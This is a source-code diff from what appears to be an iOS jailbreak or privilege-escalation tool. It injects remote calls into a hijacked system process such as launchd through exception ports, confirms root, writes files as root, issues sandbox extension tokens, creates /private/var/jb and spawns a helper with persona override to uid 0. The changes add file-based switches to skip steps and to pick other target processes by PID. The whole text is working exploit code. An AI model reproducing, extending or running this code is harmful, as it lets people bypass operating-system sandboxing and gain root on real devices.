@@ -249,6 +249,12 @@ static BOOL RCExceptionActionPortsAreClear(uint64_t rawActions, exception_mask_t
 }
 
 static BOOL RCResolveProcByName(const char* wanted, uint64_t* procOut, pid_t* pidOut, NSError** error) {
+    if (wanted && strncmp(wanted, "pid:", 4) == 0) {
+        pid_t pid = (pid_t)atoi(wanted + 4);
+        if (pid <= 0 || !RCDemoResolveProcByPID(pid, procOut)) return RCFail(error, 24, [NSString stringWithFormat:@"process pid %d was not found", (int)pid]);
+        if (pidOut) *pidOut = pid;
+        return YES;
+    }
     pid_t pid = RCDemoPIDForName(wanted);
     if (!pid || !RCDemoResolveProcByPID(pid, procOut)) return RCFail(error, 24, [NSString stringWithFormat:@"process %s was not found", wanted]);
     if (pidOut) *pidOut = pid;
@@ -761,6 +767,11 @@ static BOOL RCDuoRunOverlay(RCDuoAddressSpace* space, uint64_t targetThread, uin
     RCLog(logger, @"RC DUO CALL overlay=PASS window=0x%016llx icon=bouncing-terminus", window);
     return YES;
 }
+static BOOL RCFileExistsInDocuments(NSString* name) {
+    NSString* docs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
+    return docs.length && name.length && [[NSFileManager defaultManager] fileExistsAtPath:[docs stringByAppendingPathComponent:name]];
+}
+
 static BOOL RCDuoRunRootProof(RCDuoAddressSpace* space, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort, RCDuoExceptionMessage* pending, BOOL* pendingActive,
                               uint32_t targetPID, krw_log_block_t logger, NSError** error) {
     uint64_t getuidFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "getuid");
@@ -798,30 +809,37 @@ static BOOL RCDuoRunRootProof(RCDuoAddressSpace* space, uint64_t targetThread, u
             return NO;
     }
 
+    BOOL skipRootProof = RCFileExistsInDocuments(@"skip-root-proof.txt");
+    BOOL skipTokenIssue = RCFileExistsInDocuments(@"skip-token-issue.txt");
+    BOOL skipPersona = RCFileExistsInDocuments(@"no-persona.txt");
     uint64_t uid = 0, euid = 0, fd = 0, written = 0, closed = 0;
     if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, getuidFn, NULL, 0, NULL, 0, &uid, error, @"root-getuid") ||
         !RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, geteuidFn, NULL, 0, NULL, 0, &euid, error, @"root-geteuid"))
         return NO;
-    arguments[0] = buffer + pathOffset;
-    arguments[1] = 0x601ULL; // O_WRONLY | O_CREAT | O_TRUNC
-    arguments[2] = 0600;
-    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, openFn, arguments, 3, NULL, 0, &fd, error, @"root-open"))
-        return NO;
-    if ((int64_t)fd < 0) {
-        RCLog(logger, @"RC ROOT RESULT pid=%u getuid=%llu geteuid=%llu open_fd=%lld open_failed=1", targetPID, uid, euid, (long long)fd);
-        return RCFail(error, 180, @"remote root open failed");
+    if (!skipRootProof) {
+        arguments[0] = buffer + pathOffset;
+        arguments[1] = 0x601ULL; // O_WRONLY | O_CREAT | O_TRUNC
+        arguments[2] = 0600;
+        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, openFn, arguments, 3, NULL, 0, &fd, error, @"root-open"))
+            return NO;
+        if ((int64_t)fd < 0) {
+            RCLog(logger, @"RC ROOT RESULT pid=%u getuid=%llu geteuid=%llu open_fd=%lld open_failed=1", targetPID, uid, euid, (long long)fd);
+            return RCFail(error, 180, @"remote root open failed");
+        }
+        arguments[0] = fd;
+        arguments[1] = buffer + messageOffset;
+        arguments[2] = messageLength;
+        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, writeFn, arguments, 3, NULL, 0, &written, error, @"root-write"))
+            return NO;
+        arguments[0] = fd;
+        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, closeFn, arguments, 1, NULL, 0, &closed, error, @"root-close"))
+            return NO;
+        RCLog(logger, @"RC ROOT RESULT pid=%u getuid=%llu geteuid=%llu open_fd=%llu write=%llu/%llu close=%llu", targetPID, uid, euid, fd, written, (unsigned long long)messageLength, closed);
+        if (uid != 0 || euid != 0) return RCFail(error, 181, @"target did not report uid=0");
+        if (written != messageLength || closed != 0) return RCFail(error, 182, @"remote root write or close mismatch");
+    } else {
+        RCLog(logger, @"RC ROOT proof skipped pid=%u getuid=%llu geteuid=%llu", targetPID, uid, euid);
     }
-    arguments[0] = fd;
-    arguments[1] = buffer + messageOffset;
-    arguments[2] = messageLength;
-    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, writeFn, arguments, 3, NULL, 0, &written, error, @"root-write"))
-        return NO;
-    arguments[0] = fd;
-    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, closeFn, arguments, 1, NULL, 0, &closed, error, @"root-close"))
-        return NO;
-    RCLog(logger, @"RC ROOT RESULT pid=%u getuid=%llu geteuid=%llu open_fd=%llu write=%llu/%llu close=%llu", targetPID, uid, euid, fd, written, (unsigned long long)messageLength, closed);
-    if (uid != 0 || euid != 0) return RCFail(error, 181, @"target did not report uid=0");
-    if (written != messageLength || closed != 0) return RCFail(error, 182, @"remote root write or close mismatch");
 
     uint64_t posixSpawnFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "posix_spawn");
     uint64_t attrInitFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "posix_spawnattr_init");
@@ -837,7 +855,15 @@ static BOOL RCDuoRunRootProof(RCDuoAddressSpace* space, uint64_t targetThread, u
         return RCFail(error, 164, [NSString stringWithFormat:@"root proof spawn symbols unavailable: spawn=%d attr=%d persona=%d/%d/%d mac=%d sb=%d/%d/%d",
             posixSpawnFn != 0, attrInitFn != 0, setPersonaFn != 0, setPersonaUidFn != 0, setPersonaGidFn != 0,
             setMacPolicyInfoFn != 0, sbAttrsInitFn != 0, sbAttrsSetProfileFn != 0, sbAttrsSetContainerFn != 0]);
-    NSString* helperOutput = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject stringByAppendingPathComponent:@"helper-status.txt"];
+    NSString* helperDocs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
+    NSString* helperOutputName = @"helper-status.txt";
+    NSString* helperOutputNameFile = [helperDocs stringByAppendingPathComponent:@"helper-output-name.txt"];
+    NSString* helperOutputNameText = [NSString stringWithContentsOfFile:helperOutputNameFile encoding:NSUTF8StringEncoding error:nil];
+    if (helperOutputNameText.length) {
+        NSString* trimmedName = [helperOutputNameText stringByTrimmingCharactersInSet:[NSCharacterSet whitespaceAndNewlineCharacterSet]];
+        if (trimmedName.length) helperOutputName = trimmedName;
+    }
+    NSString* helperOutput = [helperDocs stringByAppendingPathComponent:helperOutputName];
     NSString* executable = [NSBundle.mainBundle executablePath];
     if (!executable.length || !helperOutput.length) return RCFail(error, 183, @"root helper paths were unavailable");
     const char* arg0 = executable.lastPathComponent.UTF8String ?: "Terminus";
@@ -975,7 +1001,9 @@ static BOOL RCDuoRunRootProof(RCDuoAddressSpace* space, uint64_t targetThread, u
     if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, mkdirFn, arguments, 2, NULL, 0, &jbMkdirResult, error, @"token-mkdir-jb"))
         return NO;
     RCLog(logger, @"RC ROOT MKDIR /private/var/jb ret=%lld", (long long)(int64_t)jbMkdirResult);
-    for (int i = 0; i < RCTokenCount; ++i) {
+    if (skipTokenIssue) {
+        RCLog(logger, @"RC ROOT TOKENS skipped");
+    } else for (int i = 0; i < RCTokenCount; ++i) {
         uint64_t tokenPtr = 0, tokenLen = 0, tokFd = UINT64_MAX, tokWritten = 0, tokClosed = UINT64_MAX;
         arguments[0] = remoteBuffer + tokenClassOff[i];
         arguments[1] = remoteBuffer + tokenPathOff[i];
@@ -1013,19 +1041,23 @@ static BOOL RCDuoRunRootProof(RCDuoAddressSpace* space, uint64_t targetThread, u
     if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, attrInitFn, arguments, 1, NULL, 0, &attrInitResult, error, @"spawn-attr-init"))
         return NO;
     if (attrInitResult == 0) {
-        arguments[0] = remoteBuffer + attrCellOff;
-        arguments[1] = 99; // POSIX_SPAWN_PERSONA_OVERRIDE / kPersonaOverride
-        arguments[2] = 1;  // POSIX_SPAWN_PERSONA_FLAGS_OVERRIDE
-        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setPersonaFn, arguments, 3, NULL, 0, &personaResult, error, @"spawn-persona"))
-            return NO;
-        arguments[0] = remoteBuffer + attrCellOff;
-        arguments[1] = 0;
-        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setPersonaUidFn, arguments, 2, NULL, 0, &personaUidResult, error, @"spawn-persona-uid"))
-            return NO;
-        arguments[0] = remoteBuffer + attrCellOff;
-        arguments[1] = 0;
-        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setPersonaGidFn, arguments, 2, NULL, 0, &personaGidResult, error, @"spawn-persona-gid"))
-            return NO;
+        if (skipPersona) {
+            personaResult = 0; personaUidResult = 0; personaGidResult = 0;
+        } else {
+            arguments[0] = remoteBuffer + attrCellOff;
+            arguments[1] = 99; // POSIX_SPAWN_PERSONA_OVERRIDE / kPersonaOverride
+            arguments[2] = 1;  // POSIX_SPAWN_PERSONA_FLAGS_OVERRIDE
+            if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setPersonaFn, arguments, 3, NULL, 0, &personaResult, error, @"spawn-persona"))
+                return NO;
+            arguments[0] = remoteBuffer + attrCellOff;
+            arguments[1] = 0;
+            if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setPersonaUidFn, arguments, 2, NULL, 0, &personaUidResult, error, @"spawn-persona-uid"))
+                return NO;
+            arguments[0] = remoteBuffer + attrCellOff;
+            arguments[1] = 0;
+            if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setPersonaGidFn, arguments, 2, NULL, 0, &personaGidResult, error, @"spawn-persona-gid"))
+                return NO;
+        }
         arguments[0] = remoteBuffer + sbAttrsOff;
         if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, sbAttrsInitFn, arguments, 1, NULL, 0, NULL, error, @"spawn-sbattrs-init"))
             return NO;
@@ -1148,7 +1180,7 @@ static BOOL RCRunDuoRemoteCall(const char* targetName, BOOL rootProof, krw_log_b
                                  !RCRead32(targetTask + o->task_shared_region_slide, &targetSharedCacheSlide, &operationError, @"remote-call target shared-cache slide"))) {
         goto cleanup;
     }
-    if (RCDemoPIDForName(targetName) != targetPID) {
+    if (strncmp(targetName, "pid:", 4) != 0 && RCDemoPIDForName(targetName) != targetPID) {
         operationError = RCError(40, [NSString stringWithFormat:@"PID hash target no longer matches live %s", targetName]);
         goto cleanup;
     }
@@ -1489,7 +1521,14 @@ BOOL krw_duo_remote_call(krw_log_block_t logger, NSError** error) {
 }
 
 BOOL krw_duo_root_call(krw_log_block_t logger, NSError** error) {
-    return krw_duo_run("launchd", YES, logger, error);
+    static char target[160] = "launchd";
+    NSString* docs = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject copy];
+    NSString* text = docs.length ? [NSString stringWithContentsOfFile:[docs stringByAppendingPathComponent:@"rc-target.txt"] encoding:NSUTF8StringEncoding error:nil] : nil;
+    NSString* trimmed = text.length ? [text stringByTrimmingCharactersInSet:[NSCharacterSet whitespaceAndNewlineCharacterSet]] : nil;
+    if (trimmed.length && trimmed.length < sizeof(target)) {
+        strlcpy(target, trimmed.UTF8String, sizeof(target));
+    }
+    return krw_duo_run(target, YES, logger, error);
 }
 
 BOOL krw_duo_dtapp_call(krw_log_block_t logger, NSError** error) {
